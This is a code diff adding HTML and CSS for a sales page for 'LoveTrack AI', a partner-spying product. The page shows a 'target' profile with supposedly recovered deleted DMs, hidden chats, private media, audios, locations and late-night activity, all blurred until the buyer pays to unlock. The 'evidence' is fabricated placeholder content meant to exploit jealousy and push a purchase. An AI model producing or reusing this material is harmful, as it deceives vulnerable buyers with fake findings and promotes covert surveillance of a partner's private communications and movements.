+        <p class="muted" style="font-size:13px;margin:0 0 12px;"><b class="text-danger blur-lock" id="mediaCount">35 media</b> exchanged privately with the accounts they interact with most were recovered. Blurred until you unlock.</p>
+        <div class="evidence-grid" id="mediaGrid"></div>
+        </div>
+
+    <!-- Direct audios -->
+    <div class="card">
+        <div class="card-title">Direct audios</div>
+        <p class="muted" style="font-size:13px;margin:0 0 12px;"><b class="text-danger">4 compromising audios</b> found. Listen to the preview.</p>
+        <div class="wave"><div class="play">▶</div><div class="bars" id="w1"></div><div class="dur">1:23</div></div>
+        <div class="wave"><div class="play">▶</div><div class="bars" id="w2"></div><div class="dur">0:47</div></div>
+        <div class="wave"><div class="play">▶</div><div class="bars" id="w3"></div><div class="dur">2:05</div></div>
+            </div>
+
+    <!-- Locations -->
+    <div class="card">
+        <div class="card-title">Suspicious locations</div>
+        <p class="muted" style="font-size:13px;margin:0 0 12px;"><b class="text-danger">3 locations</b> detected in the last 14 days, near undisclosed meeting points.</p>
+        <div id="geoWidget" data-geo-widget data-geo-mode="full" data-geo-cta="#plans"></div>
+            </div>
+
+    <p class="loss-note">Tomorrow you'll still be wondering — or you'll finally know the truth.</p>
+
+    <!-- ===== APP MOCKUPS (iOS) ===== -->
+    <style>
+    .ltm{margin:30px -6px 26px;text-align:center}
+    .ltm h3{font-size:21px;font-weight:900;letter-spacing:-.4px;margin:0 0 4px;color:#0f1115}
+    .ltm h3 em{font-style:normal;color:#E8475F}
+    .ltm .ltm-sub{font-size:13.5px;color:#6b7280;margin:0 0 16px}
+    .ltm-rail{display:flex;gap:16px;overflow-x:auto;scroll-snap-type:x mandatory;-webkit-overflow-scrolling:touch;padding:6px 24px 18px;scrollbar-width:none;scroll-behavior:smooth}
+    .ltm-rail::-webkit-scrollbar{display:none}
+    .ltm-item{flex:0 0 262px;width:262px;min-width:262px;max-width:262px;scroll-snap-align:center}
+    .ltm-ph{position:relative;width:262px;box-sizing:border-box;background:#111;border-radius:42px;padding:8px;box-shadow:0 30px 60px -12px rgba(0,0,0,.35),inset 0 0 0 1.5px #3a3a3c,inset 0 0 0 4px #1c1c1e}
+    .ltm-ph:before{content:"";position:absolute;top:17px;left:50%;transform:translateX(-50%);width:78px;height:22px;background:#000;border-radius:12px;z-index:3}
+    .ltm-sc{position:relative;background:#f2f2f7;border-radius:34px;overflow:hidden;height:500px;text-align:left;font-family:-apple-system,BlinkMacSystemFont,'SF Pro Text','Inter',sans-serif}
+    .ltm-sb{display:flex;justify-content:space-between;align-items:center;height:44px;padding:4px 26px 0;font-size:13px;font-weight:600;color:#000}
+    .ltm-sb .r{display:flex;gap:5px;align-items:center}
+    .ltm-ab{display:flex;align-items:center;gap:6px;padding:2px 14px 6px}
+    .ltm-ab svg.lg{width:20px;height:20px}
+    .ltm-ab b{font-size:12px;font-weight:800;letter-spacing:-.2px;color:#111}
+    .ltm-ab .ai{background:linear-gradient(135deg,#E8475F,#F06292);color:#fff;font-size:7.5px;font-weight:800;padding:2px 4px;border-radius:3px}
+    .ltm-ab .st{margin-left:auto;font-size:9.5px;font-weight:700;padding:3px 8px;border-radius:99px;display:flex;align-items:center;gap:4px}
+    .st.live{background:#e3f9ea;color:#15803d}.st.live:before{content:"";width:5px;height:5px;border-radius:50%;background:#22c55e;animation:ltmP 1.3s infinite}
+    .st.sync{background:#e5f1ff;color:#0a6cff}.st.rec{background:#ffe9ee;color:#d6294b}.st.warn{background:#fef3c7;color:#b45309}
+    @keyframes ltmP{50%{opacity:.3}}
+    .ltm-t{font-size:23px;font-weight:800;letter-spacing:-.5px;color:#000;padding:2px 16px 0;margin:0}
+    .ltm-ts{font-size:11px;color:#8e8e93;padding:0 16px 10px}
+    .ltm-c{background:#fff;border-radius:14px;margin:0 10px 8px;padding:10px 11px;box-shadow:0 1px 2px rgba(0,0,0,.05)}
+    .ltm-tg{display:flex;align-items:center;gap:10px}
+    .ltm-av{width:42px;height:42px;border-radius:50%;object-fit:cover;flex:none;background:linear-gradient(135deg,#ff5fa2,#d62976,#7b3ff2);padding:2px}
+    .ltm-tg .n{font-size:13.5px;font-weight:700;color:#000;line-height:1.2}
+    .ltm-tg .u{font-size:11px;color:#8e8e93}
+    .ltm-tg .on{font-size:10.5px;color:#15803d;font-weight:600;margin-top:1px}
+    .ltm-g4{display:grid;grid-template-columns:repeat(4,1fr);gap:6px;margin:0 10px 8px}
+    .ltm-g4 div{background:#fff;border-radius:12px;padding:8px 2px;text-align:center;box-shadow:0 1px 2px rgba(0,0,0,.05)}
+    .ltm-g4 b{display:block;font-size:17px;font-weight:800;color:#000;letter-spacing:-.3px}
+    .ltm-g4 b.r{color:#E8475F}
+    .ltm-g4 span{font-size:8.5px;color:#8e8e93;text-transform:uppercase;letter-spacing:.3px;font-weight:600}
+    .ltm-row{display:flex;align-items:center;gap:9px;padding:7px 0;border-bottom:.5px solid #e5e5ea}
+    .ltm-row:last-child{border-bottom:0}
+    .ltm-ic{width:28px;height:28px;border-radius:7px;flex:none;display:grid;place-items:center}
+    .ltm-ic svg{width:16px;height:16px}
+    .ltm-row .tx{flex:1;min-width:0}
+    .ltm-row .a{font-size:12px;font-weight:600;color:#000}
+    .ltm-row .b{font-size:10px;color:#8e8e93;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+    .ltm-bar{width:46px;height:4px;border-radius:99px;background:#e5e5ea;overflow:hidden;flex:none}
+    .ltm-bar i{display:block;height:100%;border-radius:99px;background:#34c759}
+    .ltm-alert{margin:0 10px;background:linear-gradient(135deg,#E8475F,#d6366b);border-radius:14px;padding:9px 11px;color:#fff;display:flex;align-items:center;gap:9px;min-width:0}
+    .ltm-alert>div{flex:1;min-width:0}
+    .ltm-alert .a{font-size:11.5px;font-weight:700;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+    .ltm-alert .b{font-size:10px;opacity:.85}
+    .ltm-alert .k{margin-left:auto;background:#fff;color:#E8475F;font-size:10px;font-weight:800;padding:5px 10px;border-radius:99px;flex:none}
+    .ltm-dm{display:flex;align-items:center;gap:10px;padding:7px 14px;background:#fff}
+    .ltm-dm+.ltm-dm{border-top:.5px solid #efeff4}
+    .ltm-dm .p{width:38px;height:38px;border-radius:50%;flex:none;display:grid;place-items:center;color:#fff;font-weight:700;font-size:14px}
+    .ltm-dm .tx{flex:1;min-width:0}
+    .ltm-dm .a{font-size:12.5px;font-weight:600;color:#000;display:flex;align-items:center;gap:5px}
+    .ltm-dm .b{font-size:11px;color:#8e8e93;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+    .ltm-dm .b.bl{filter:blur(3px)}
+    .ltm-dm .m{font-size:10px;color:#8e8e93;flex:none;text-align:right}
+    .tag{font-size:8px;font-weight:800;padding:1.5px 5px;border-radius:4px;letter-spacing:.2px}
+    .tag.d{background:#ffe4e8;color:#e11d48}.tag.v{background:#ede9fe;color:#7c3aed}.tag.h{background:#fef3c7;color:#b45309}.tag.g{background:#e3f9ea;color:#15803d}
+    .dot{width:7px;height:7px;border-radius:50%;background:#0a84ff;display:inline-block}
+    .ltm-tab{position:absolute;bottom:0;left:0;right:0;height:58px;background:rgba(249,249,249,.94);backdrop-filter:blur(10px);border-top:.5px solid #d1d1d6;display:flex;justify-content:space-around;padding-top:7px}
+    .ltm-tab span{display:flex;flex-direction:column;align-items:center;gap:2px;font-size:9px;color:#8e8e93;font-weight:500}
+    .ltm-tab span.on{color:#E8475F}
+    .ltm-tab svg{width:20px;height:20px}
+    .ltm-home{position:absolute;bottom:6px;left:50%;transform:translateX(-50%);width:96px;height:4px;border-radius:99px;background:#000;z-index:4}
+    .ltm-ch{background:#fff}
+    .ltm-chh{display:flex;align-items:center;gap:8px;padding:4px 12px 8px;border-bottom:.5px solid #e5e5ea}
+    .ltm-chh .p{width:30px;height:30px;border-radius:50%;background:linear-gradient(135deg,#f472b6,#a855f7);display:grid;place-items:center;color:#fff;font-size:12px;font-weight:700}
+    .ltm-chh .a{font-size:12.5px;font-weight:700;color:#000}
+    .ltm-chh .b{font-size:9.5px;color:#8e8e93}
+    .ltm-msgs{padding:10px 10px 70px;display:flex;flex-direction:column;gap:6px}
+    .bb{max-width:78%;padding:7px 11px;border-radius:17px;font-size:11.5px;line-height:1.35}
+    .bb.in{background:#efeff4;color:#000;align-self:flex-start;border-bottom-left-radius:5px}
+    .bb.out{background:linear-gradient(135deg,#7c3aed,#d6294b);color:#fff;align-self:flex-end;border-bottom-right-radius:5px}
+    .bb.del{background:#fff;border:1.5px dashed #f43f5e;color:#000;align-self:flex-start;border-bottom-left-radius:5px}
+    .bb .rl{display:block;font-size:8.5px;font-weight:800;color:#e11d48;letter-spacing:.3px;margin-bottom:2px}
+    .bb .bl{filter:blur(4px)}
+    .ts{font-size:9px;color:#8e8e93;text-align:center;margin:4px 0}
+    .vn{display:flex;align-items:center;gap:7px}
+    .vn i{display:flex;gap:2px;align-items:center;height:16px}
+    .vn i b{width:2.5px;border-radius:2px;background:currentColor;opacity:.8}
+    .ph{width:120px;height:90px;border-radius:14px;background:linear-gradient(135deg,#fda4af,#c084fc);filter:blur(6px);align-self:flex-start}
+    .ltm-map{position:relative;height:190px;margin:0 10px 8px;border-radius:14px;overflow:hidden;background:#e8eef3;background-image:linear-gradient(#d7dee5 1px,transparent 1px),linear-gradient(90deg,#d7dee5 1px,transparent 1px);background-size:22px 22px}
+    .ltm-map .rd{position:absolute;background:#fff;box-shadow:0 0 0 1px #d0d7de}
+    .ltm-map .pk{position:absolute;width:16px;height:16px;border-radius:50% 50% 50% 0;transform:rotate(-45deg);box-shadow:0 2px 6px rgba(0,0,0,.3)}
+    .ltm-map .me{position:absolute;width:14px;height:14px;border-radius:50%;background:#0a84ff;border:2.5px solid #fff;box-shadow:0 0 0 8px rgba(10,132,255,.2)}
+    .ltm-map .lb{position:absolute;background:#fff;border-radius:8px;padding:3px 7px;font-size:9px;font-weight:700;color:#000;box-shadow:0 2px 6px rgba(0,0,0,.15);white-space:nowrap}
+    /* notifications */
+    .ltm-nt{margin:0 10px 6px;background:rgba(255,255,255,.92);backdrop-filter:blur(8px);border-radius:14px;padding:7px 10px;display:flex;gap:9px;align-items:flex-start;box-shadow:0 2px 8px rgba(0,0,0,.08)}
+    .ltm-nt .ic{width:30px;height:30px;border-radius:8px;flex:none;display:grid;place-items:center}
+    .ltm-nt .ic svg{width:17px;height:17px}
+    .ltm-nt .tx{flex:1;min-width:0}
+    .ltm-nt .h{display:flex;justify-content:space-between;font-size:9.5px;color:#8e8e93;font-weight:600;text-transform:uppercase;letter-spacing:.3px}
+    .ltm-nt .a{font-size:11.5px;font-weight:700;color:#000;margin-top:1px;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+    .ltm-nt .b{font-size:10.5px;color:#3a3a3c;line-height:1.3}
+    .ltm-nt .b .bl{filter:blur(3px)}
+    /* contacts ranking */
+    .ltm-ct{display:flex;align-items:center;gap:8px;padding:5.5px 0;border-bottom:.5px solid #e5e5ea}
+    .ltm-ct:last-child{border-bottom:0}
+    .ltm-ct .rk{width:18px;font-size:12px;font-weight:800;color:#8e8e93;text-align:center;flex:none}
+    .ltm-ct .rk.top{color:#E8475F}
+    .ltm-ct .p{width:30px;height:30px;border-radius:50%;flex:none;display:grid;place-items:center;color:#fff;font-weight:700;font-size:13px}
+    .ltm-ct .tx{flex:1;min-width:0}
+    .ltm-ct .a{font-size:12px;font-weight:700;color:#000;display:flex;align-items:center;gap:4px}
+    .ltm-ct .b{font-size:9.5px;color:#8e8e93}
+    .ltm-ct .sc{flex:none;text-align:right}
+    .ltm-ct .sc b{display:block;font-size:13px;font-weight:800;color:#000}
+    .ltm-ct .sc span{font-size:8.5px;color:#8e8e93}
+    .ltm-ct .ibar{height:3px;border-radius:99px;background:#e5e5ea;margin-top:3px;overflow:hidden}
+    .ltm-ct .ibar i{display:block;height:100%;border-radius:99px;background:linear-gradient(90deg,#E8475F,#F06292)}
+    /* activity chart */
+    .ltm-chart{display:flex;align-items:flex-end;gap:3px;height:92px;padding:0 4px;margin-bottom:4px}
+    .ltm-chart i{flex:1;border-radius:3px 3px 0 0;background:#d1d1d6;min-height:4px}
+    .ltm-chart i.hot{background:linear-gradient(180deg,#f43f5e,#E8475F)}
+    .ltm-chart i.warm{background:#fb923c}
+    .ltm-hrs{display:flex;justify-content:space-between;font-size:8px;color:#8e8e93;padding:0 4px;font-weight:600}
+    .ltm-kpi{display:grid;grid-template-columns:1fr 1fr;gap:6px;margin:0 10px 8px}
+    .ltm-kpi div{background:#fff;border-radius:12px;padding:9px 10px;box-shadow:0 1px 2px rgba(0,0,0,.05)}
+    .ltm-kpi b{display:block;font-size:16px;font-weight:800;color:#000;letter-spacing:-.3px}
+    .ltm-kpi b.r{color:#E8475F}
+    .ltm-kpi span{font-size:9px;color:#8e8e93;line-height:1.25;display:block}
+    .ltm-cap{margin-top:12px;width:262px;box-sizing:border-box;text-align:left;background:#fff;border:1px solid #eef0f3;border-radius:14px;padding:11px 13px}
+    .ltm-cap .k{display:inline-block;font-size:9.5px;font-weight:800;letter-spacing:.5px;padding:2px 7px;border-radius:5px;margin-bottom:5px}
+    .ltm-cap .t{font-size:14px;font-weight:800;color:#0f1115;margin:0 0 2px}
+    .ltm-cap .s{font-size:12px;color:#6b7280;line-height:1.4;margin:0}
+    .ltm-dots{display:flex;justify-content:center;gap:6px;margin-top:4px}
+    .ltm-dots i{width:7px;height:7px;border-radius:99px;background:#d1d5db;transition:all .25s}
+    .ltm-dots i.on{width:20px;background:#E8475F}
+    .ltm-hint{font-size:11.5px;color:#9ca3af;margin-top:8px}
+    </style>
+
+    <svg width="0" height="0" style="position:absolute"><defs>
+        <linearGradient id="ltmG" x1="0" y1="0" x2="100" y2="100" gradientUnits="userSpaceOnUse"><stop stop-color="#E8475F"/><stop offset="1" stop-color="#F06292"/></linearGradient>
+        <symbol id="ltmLogo" viewBox="0 0 100 100"><path d="M50 88C50 88 12 62 12 36c0-14 11-25 25-25 8 0 13 4 13 4s5-4 13-4c14 0 25 11 25 25C88 62 50 88 50 88z" fill="url(#ltmG)"/><circle cx="54" cy="46" r="14" stroke="#fff" stroke-width="6" fill="none"/><line x1="64" y1="56" x2="78" y2="70" stroke="#fff" stroke-width="6" stroke-linecap="round"/></symbol>
+        <symbol id="ltmSig" viewBox="0 0 18 12"><rect x="0" y="8" width="3" height="4" rx="1"/><rect x="5" y="5.5" width="3" height="6.5" rx="1"/><rect x="10" y="3" width="3" height="9" rx="1"/><rect x="15" y="0" width="3" height="12" rx="1"/></symbol>
+        <symbol id="ltmWifi" viewBox="0 0 16 12"><path d="M8 11.5l2.2-2.6a3.3 3.3 0 00-4.4 0L8 11.5zM3.3 6.4a7 7 0 019.4 0l1.6-1.9a9.6 9.6 0 00-12.6 0l1.6 1.9z"/></symbol>
+        <symbol id="ltmBat" viewBox="0 0 26 12"><rect x=".5" y=".5" width="22" height="11" rx="3" fill="none" stroke="currentColor" opacity=".4"/><rect x="2" y="2" width="17" height="8" rx="1.8"/><rect x="23.5" y="4" width="1.8" height="4" rx=".9" opacity=".4"/></symbol>
+        <symbol id="ltmTabs" viewBox="0 0 1 1"></symbol>
+    </defs></svg>
+
+    <div class="ltm">
+        <h3>See What's Inside <em>LoveTrack AI</em></h3>
+        <p class="ltm-sub">This is exactly what you'll see after unlocking</p>
+
+        <div class="ltm-rail" id="ltmRail">
+
+            <!-- 1. DASHBOARD -->
+            <div class="ltm-item">
+                <div class="ltm-ph"><div class="ltm-sc">
+                    <div class="ltm-sb"><span>9:41</span><span class="r"><svg width="18" height="12"><use href="#ltmSig"/></svg><svg width="16" height="12"><use href="#ltmWifi"/></svg><svg width="26" height="12" style="color:#000"><use href="#ltmBat"/></svg></span></div>
+                    <div class="ltm-ab"><svg class="lg"><use href="#ltmLogo"/></svg><b>LoveTrack</b><span class="ai">AI</span><span class="st live">LIVE</span></div>
+                    <div class="ltm-t">Dashboard</div>
+                    <div class="ltm-ts">Full target overview · updated now</div>
+                    <div class="ltm-c ltm-tg">
+                        <img class="ltm-av ltm-dyn-av" alt="" src="data:image/gif;base64,R0lGODlhAQABAAAAACw=">
+                        <div><div class="n ltm-dyn-name">Target profile</div><div class="u ltm-dyn-user">@target</div><div class="on">● Active 2 min ago</div></div>
+                    </div>
+                    <div class="ltm-g4">
+                        <div><b>186</b><span>DMs</span></div>
+                        <div><b class="r">14</b><span>Deleted</span></div>
+                        <div><b>9</b><span>Calls</span></div>
+                        <div><b>6</b><span>Places</span></div>
+                    </div>
+                    <div class="ltm-c">
+                        <div class="ltm-row"><span class="ltm-ic" style="background:linear-gradient(45deg,#ff5fa2,#d62976,#a24bff)"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.2"><path d="M21 11.5a8.4 8.4 0 0 1-12 7.6L3 21l1.9-5.8A8.4 8.4 0 1 1 21 11.5z"/></svg></span><div class="tx"><div class="a">Direct Messages</div><div class="b">186 DMs · 4 stories viewed</div></div><span class="ltm-bar"><i style="width:92%"></i></span></div>
+                        <div class="ltm-row"><span class="ltm-ic" style="background:#25d366"><svg viewBox="0 0 24 24" fill="#fff"><path d="M12 2a10 10 0 00-8.6 15.1L2 22l5-1.3A10 10 0 1012 2zm5.3 13.9c-.2.6-1.3 1.2-1.8 1.2-.5.1-1 .2-3.3-.7-2.8-1.1-4.5-3.9-4.7-4.1-.1-.2-1.1-1.5-1.1-2.8s.7-2 .9-2.3c.3-.3.6-.3.7-.3h.6c.2 0 .4 0 .6.5l.9 2.1c.1.2.1.3 0 .5l-.4.6-.4.4c-.1.2-.3.3-.1.6.2.3.8 1.3 1.7 2.1 1.2 1 2.1 1.3 2.4 1.5.3.1.5.1.7-.1l.9-1.1c.2-.3.4-.2.7-.1l2 1c.3.1.5.2.5.3.1.1.1.7-.1 1.3z"/></svg></span><div class="tx"><div class="a">WhatsApp</div><div class="b">Linked via phone number</div></div><span class="ltm-bar"><i style="width:78%"></i></span></div>
+                        <div class="ltm-row"><span class="ltm-ic" style="background:#0a84ff"><svg viewBox="0 0 24 24" fill="#fff"><path d="M12 2a7 7 0 00-7 7c0 5.2 7 13 7 13s7-7.8 7-13a7 7 0 00-7-7zm0 9.5A2.5 2.5 0 1112 6.5a2.5 2.5 0 010 5z"/></svg></span><div class="tx"><div class="a">Location</div><div class="b">Last seen 11 min ago</div></div><span class="ltm-bar"><i style="width:64%"></i></span></div>
+                    </div>
+                    <div class="ltm-alert"><svg width="20" height="20" viewBox="0 0 24 24" fill="#fff"><path d="M12 2L1 21h22L12 2zm1 15h-2v-2h2v2zm0-4h-2V9h2v4z"/></svg><div><div class="a">14 deleted messages found</div><div class="b">Recovered from the last 72h</div></div><span class="k">Open</span></div>
+                    <div class="ltm-home"></div>
+                </div></div>
+                <div class="ltm-cap"><span class="k" style="background:#e3f9ea;color:#15803d">LIVE</span><p class="t">Dashboard</p><p class="s">Everything about the profile in one screen — messages, calls, places and activity.</p></div>
+            </div>
+
+            <!-- 2. DIRECT INBOX -->
+            <div class="ltm-item">
+                <div class="ltm-ph"><div class="ltm-sc" style="background:#fff">
+                    <div class="ltm-sb"><span>9:41</span><span class="r"><svg width="18" height="12"><use href="#ltmSig"/></svg><svg width="16" height="12"><use href="#ltmWifi"/></svg><svg width="26" height="12" style="color:#000"><use href="#ltmBat"/></svg></span></div>
+                    <div class="ltm-ab"><svg class="lg"><use href="#ltmLogo"/></svg><b>LoveTrack</b><span class="ai">AI</span><span class="st sync">✓ Synced</span></div>
+                    <div class="ltm-t">Direct</div>
+                    <div class="ltm-ts"><span class="ltm-dyn-user">@target</span> · 42 chats · 6 hidden</div>
+                    <div class="ltm-dm"><span class="p" style="background:linear-gradient(135deg,#f472b6,#a855f7)" data-n="0">J</span><div class="tx"><div class="a"><span data-nm="0">Jess</span> ✨ <span class="tag d">DELETED</span></div><div class="b bl">don't tell anyone about last night</div></div><div class="m">2:14 AM<br><span class="dot"></span></div></div>
+                    <div class="ltm-dm"><span class="p" style="background:linear-gradient(135deg,#fb923c,#ef4444)" data-n="1">M</span><div class="tx"><div class="a"><span data-nm="1">Mia</span> <span class="tag v">VANISH</span></div><div class="b">Sent a photo · view once</div></div><div class="m">1:47 AM<br><span class="dot"></span></div></div>
+                    <div class="ltm-dm"><span class="p" style="background:linear-gradient(135deg,#38bdf8,#6366f1)" data-n="2">A</span><div class="tx"><div class="a"><span data-nm="2">Alex</span></div><div class="b bl">can you call me when you're alone</div></div><div class="m">11:32 PM</div></div>
+                    <div class="ltm-dm"><span class="p" style="background:linear-gradient(135deg,#34d399,#0ea5e9)" data-n="3">S</span><div class="tx"><div class="a"><span data-nm="3">Sarah</span> <span class="tag h">HIDDEN</span></div><div class="b">Voice message · 0:47</div></div><div class="m">Yesterday</div></div>
+                    <div class="ltm-dm"><span class="p" style="background:#8e8e93">?</span><div class="tx"><div class="a">Unknown <span class="tag d">DELETED</span></div><div class="b">Chat removed · 23 messages</div></div><div class="m">Mon</div></div>
+                    <div class="ltm-tab">
+                        <span><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M3 11l9-8 9 8v10H3z"/></svg>Home</span>
+                        <span class="on"><svg viewBox="0 0 24 24" fill="currentColor"><path d="M2 21l2-6a9 9 0 113 3z"/></svg>Direct</span>
+                        <span><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="10" r="3"/><path d="M12 2a8 8 0 00-8 8c0 6 8 12 8 12s8-6 8-12a8 8 0 00-8-8z"/></svg>Places</span>
+                        <span><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M18 8A6 6 0 006 8c0 7-3 9-3 9h18s-3-2-3-9"/></svg>Alerts</span>
+                    </div>
+                    <div class="ltm-home"></div>
+                </div></div>
+                <div class="ltm-cap"><span class="k" style="background:#e5f1ff;color:#0a6cff">SYNCED</span><p class="t">Every DM, even deleted ones</p><p class="s">Hidden chats, vanish mode and deleted conversations — all in one inbox.</p></div>
+            </div>
+
+            <!-- 3. RECOVERED CHAT -->
+            <div class="ltm-item">
+                <div class="ltm-ph"><div class="ltm-sc ltm-ch">
+                    <div class="ltm-sb"><span>9:41</span><span class="r"><svg width="18" height="12"><use href="#ltmSig"/></svg><svg width="16" height="12"><use href="#ltmWifi"/></svg><svg width="26" height="12" style="color:#000"><use href="#ltmBat"/></svg></span></div>
+                    <div class="ltm-chh"><svg width="10" height="16" viewBox="0 0 10 16" fill="none" stroke="#0a84ff" stroke-width="2.4"><path d="M8 2L2 8l6 6"/></svg><span class="p" data-n="0">J</span><div><div class="a"><span data-nm="0">Jess</span> ✨</div><div class="b">Active now</div></div><span class="st rec" style="margin-left:auto;font-size:9px;font-weight:800;padding:3px 7px;border-radius:99px">RECOVERED</span></div>
+                    <div class="ltm-msgs">
+                        <div class="ts">Today 1:58 AM</div>
+                        <div class="bb in">are you still awake? 👀</div>
+                        <div class="bb out">yeah can't sleep</div>
+                        <div class="bb in">I keep thinking about <span class="bl">what happened</span></div>
+                        <div class="bb del"><span class="rl">⟲ DELETED · RECOVERED</span>don't tell anyone about <span class="bl">last night ok?</span></div>
+                        <div class="bb out vn"><svg width="12" height="12" viewBox="0 0 24 24" fill="#fff"><path d="M8 5v14l11-7z"/></svg><i><b style="height:6px"></b><b style="height:12px"></b><b style="height:9px"></b><b style="height:15px"></b><b style="height:7px"></b><b style="height:13px"></b><b style="height:10px"></b><b style="height:5px"></b><b style="height:11px"></b></i>0:47</div>
+                        <div class="ph"></div>
+                        <div class="bb del"><span class="rl">⟲ DELETED · RECOVERED</span><span class="bl">same place tomorrow? I'll be alone</span></div>
+                        <div class="ts">Seen 2:14 AM</div>
+                    </div>
+                    <div class="ltm-tab">
+                        <span><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M3 11l9-8 9 8v10H3z"/></svg>Home</span>
+                        <span class="on"><svg viewBox="0 0 24 24" fill="currentColor"><path d="M2 21l2-6a9 9 0 113 3z"/></svg>Direct</span>
+                        <span><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="10" r="3"/><path d="M12 2a8 8 0 00-8 8c0 6 8 12 8 12s8-6 8-12a8 8 0 00-8-8z"/></svg>Places</span>
+                        <span><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M18 8A6 6 0 006 8c0 7-3 9-3 9h18s-3-2-3-9"/></svg>Alerts</span>
+                    </div>
+                    <div class="ltm-home"></div>
+                </div></div>
+                <div class="ltm-cap"><span class="k" style="background:#ffe9ee;color:#d6294b">RECOVERED</span><p class="t">Read what they erased</p><p class="s">Deleted texts, voice notes and photos restored inside the original conversation.</p></div>
+            </div>
+
+            <!-- 4. TOP CONTACTS -->
+            <div class="ltm-item">
+                <div class="ltm-ph"><div class="ltm-sc">
+                    <div class="ltm-sb"><span>9:41</span><span class="r"><svg width="18" height="12"><use href="#ltmSig"/></svg><svg width="16" height="12"><use href="#ltmWifi"/></svg><svg width="26" height="12" style="color:#000"><use href="#ltmBat"/></svg></span></div>
+                    <div class="ltm-ab"><svg class="lg"><use href="#ltmLogo"/></svg><b>LoveTrack</b><span class="ai">AI</span><span class="st warn">30 DAYS</span></div>
+                    <div class="ltm-t">Top Contacts</div>
+                    <div class="ltm-ts">Who <span class="ltm-dyn-user">@target</span> talks to the most</div>
+                    <div class="ltm-c">
+                        <div class="ltm-ct"><span class="rk top">1</span><span class="p" style="background:linear-gradient(135deg,#f472b6,#a855f7)" data-n="0">J</span><div class="tx"><div class="a"><span data-nm="0">Jess</span> <span class="tag d">NOT FOLLOWING</span></div><div class="b">312 msgs · 11 calls · mostly 11PM–3AM</div><div class="ibar"><i style="width:94%"></i></div></div><div class="sc"><b>94</b><span>score</span></div></div>
+                        <div class="ltm-ct"><span class="rk top">2</span><span class="p" style="background:linear-gradient(135deg,#fb923c,#ef4444)" data-n="1">M</span><div class="tx"><div class="a"><span data-nm="1">Mia</span> <span class="tag h">CLOSE FRIENDS</span></div><div class="b">187 msgs · 23 photos · 4 deleted</div><div class="ibar"><i style="width:71%"></i></div></div><div class="sc"><b>71</b><span>score</span></div></div>
+                        <div class="ltm-ct"><span class="rk">3</span><span class="p" style="background:linear-gradient(135deg,#38bdf8,#6366f1)" data-n="2">A</span><div class="tx"><div class="a"><span data-nm="2">Alex</span></div><div class="b">96 msgs · 2 voice notes</div><div class="ibar"><i style="width:48%"></i></div></div><div class="sc"><b>48</b><span>score</span></div></div>
+                        <div class="ltm-ct"><span class="rk">4</span><span class="p" style="background:linear-gradient(135deg,#34d399,#0ea5e9)" data-n="3">S</span><div class="tx"><div class="a"><span data-nm="3">Sarah</span> <span class="tag v">SECRET ACC</span></div><div class="b">54 msgs · 2nd account found</div><div class="ibar"><i style="width:33%"></i></div></div><div class="sc"><b>33</b><span>score</span></div></div>
+                        <div class="ltm-ct"><span class="rk">5</span><span class="p" style="background:linear-gradient(135deg,#a3a3a3,#525252)">You</span><div class="tx"><div class="a">You</div><div class="b">41 msgs this month</div><div class="ibar"><i style="width:19%;background:#8e8e93"></i></div></div><div class="sc"><b>19</b><span>score</span></div></div>
+                    </div>
+                    <div class="ltm-alert" style="background:linear-gradient(135deg,#7c3aed,#a855f7)"><svg width="20" height="20" viewBox="0 0 24 24" fill="#fff"><path d="M12 12a5 5 0 100-10 5 5 0 000 10zm0 2c-5 0-9 2.5-9 5v3h18v-3c0-2.5-4-5-9-5z"/></svg><div><div class="a">#1 contact isn't followed</div><div class="b">Hidden interaction detected</div></div><span class="k" style="color:#7c3aed">See</span></div>
+                    <div class="ltm-home"></div>
+                </div></div>
+                <div class="ltm-cap"><span class="k" style="background:#fef3c7;color:#b45309">RANKING</span><p class="t">Who they talk to the most</p><p class="s">Ranked by messages, calls and late-night activity — and where you stand.</p></div>
+            </div>
+
+            <!-- 5. NIGHT ACTIVITY -->
+            <div class="ltm-item">
+                <div class="ltm-ph"><div class="ltm-sc">
+                    <div class="ltm-sb"><span>9:41</span><span class="r"><svg width="18" height="12"><use href="#ltmSig"/></svg><svg width="16" height="12"><use href="#ltmWifi"/></svg><svg width="26" height="12" style="color:#000"><use href="#ltmBat"/></svg></span></div>
+                    <div class="ltm-ab"><svg class="lg"><use href="#ltmLogo"/></svg><b>LoveTrack</b><span class="ai">AI</span><span class="st rec">⚠ 3 FLAGS</span></div>
+                    <div class="ltm-t">Activity</div>
+                    <div class="ltm-ts">Last 7 days · by hour</div>
+                    <div class="ltm-c">
+                        <div class="ltm-chart">
+                            <i style="height:22%"></i><i class="hot" style="height:88%"></i><i class="hot" style="height:100%"></i><i class="hot" style="height:76%"></i><i style="height:14%"></i><i style="height:6%"></i><i style="height:4%"></i><i style="height:18%"></i><i style="height:32%"></i><i style="height:40%"></i><i style="height:36%"></i><i style="height:44%"></i><i style="height:38%"></i><i style="height:30%"></i><i style="height:28%"></i><i style="height:34%"></i><i style="height:42%"></i><i style="height:36%"></i><i style="height:26%"></i><i style="height:30%"></i><i style="height:48%"></i><i class="warm" style="height:62%"></i><i class="warm" style="height:70%"></i><i class="hot" style="height:82%"></i>
+                        </div>
+                        <div class="ltm-hrs"><span>12AM</span><span>6AM</span><span>12PM</span><span>6PM</span><span>11PM</span></div>
+                    </div>
+                    <div class="ltm-kpi">
+                        <div><b class="r">47 min</b><span>online 1:00–1:47 AM<br>0 messages to you</span></div>
+                        <div><b class="r">14</b><span>messages deleted<br>within 60 seconds</span></div>
+                        <div><b>6×</b><span>"last seen" hidden<br>after 11 PM</span></div>
+                        <div><b>3</b><span>nights with activity<br>while "asleep"</span></div>
+                    </div>
